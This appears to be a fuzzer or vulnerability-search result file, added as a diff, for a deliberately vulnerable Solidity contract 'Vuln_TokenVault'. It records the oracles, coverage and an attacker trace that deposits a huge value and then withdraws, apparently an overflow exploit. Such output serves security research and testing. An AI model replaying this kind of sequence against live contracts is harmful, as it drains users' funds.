@@ -1,0 +1,29 @@
+{
+ "file": "unchecked/Vuln_TokenVault.sol",
+ "seed": 4,
+ "budget": 3000,
+ "config": "G-Q",
+ "found": true,
+ "oracle": "O1+O2",
+ "profit_usd": 2e-18,
+ "victim_loss_usd": 10000.0,
+ "sequences": 119,
+ "txs": 505,
+ "seconds": 1.299,
+ "corpus": 25,
+ "coverage": 45,
+ "o1_time_hits": 1,
+ "trace": [
+  "attacker: target.deposit(57896044618658097711785492504343953926634992332820282019728792003956564819967)",
+  "attacker: target.withdraw(2)"
+ ],
+ "functions": [
+  "deposit",
+  "withdraw"
+ ],
+ "o1_time_example": [
+  "tua thời gian 691200 giây",
+  "attacker: target.deposit(57896044618658097711785492504343953926634992332820282019728792003956564819967)",
+  "attacker: target.withdraw(2)"
+ ]
+}
